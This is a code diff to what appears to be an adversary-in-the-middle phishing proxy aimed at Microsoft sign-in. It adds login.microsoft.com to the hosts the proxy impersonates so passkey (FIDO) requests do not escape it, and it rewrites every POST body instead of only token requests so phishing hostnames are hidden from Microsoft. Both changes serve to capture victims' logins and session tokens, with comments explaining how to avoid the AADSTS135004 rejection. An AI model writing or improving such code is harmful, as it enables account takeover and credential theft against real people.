@@ -1044,6 +1044,14 @@ func NewEngine(config *ConfigManager, store *DataStore, lures *LureStore) (*Engi
 	for orig, phish := range e.reverseHost {
 		e.autoPairs = append(e.autoPairs, autoPair{orig: orig, phish: phish})
 	}
+	// login.microsoft.com is Microsoft's alias for the login host and is not
+	// a proxy host of its own. The sign-in options page points its passkey
+	// (FIDO) calls at it, so map it onto the landing host too. Left alone the
+	// browser leaves the proxy and AAD rejects the phish postBackUrl with
+	// AADSTS135004.
+	if phish, ok := e.reverseHost["login.microsoftonline.com"]; ok {
+		e.autoPairs = append(e.autoPairs, autoPair{orig: "login.microsoft.com", phish: phish})
+	}
 	sort.Slice(e.autoPairs, func(i, j int) bool {
 		return len(e.autoPairs[i].orig) > len(e.autoPairs[j].orig)
 	})
@@ -2060,7 +2068,10 @@ func (e *Engine) ServeHTTP(w http.ResponseWriter, r *http.Request) {
 	}
 	r = r.WithContext(context.WithValue(r.Context(), victimCtxKey, victimID))
 
-	if r.Method == http.MethodPost && reTokenEndpoint.MatchString(r.URL.Path) && bodyBytes != nil {
+	// Any POST body may carry a phish host: the token request, the passkey
+	// (FIDO) hand-off with its postBackUrl, the login form's resume URL. Put
+	// the upstream names back before the request leaves for Microsoft.
+	if r.Method == http.MethodPost && bodyBytes != nil {
 		restored := e.restoreTokenBody(bodyBytes)
 		r.Body = io.NopCloser(bytes.NewReader(restored))
 		r.ContentLength = int64(len(restored))
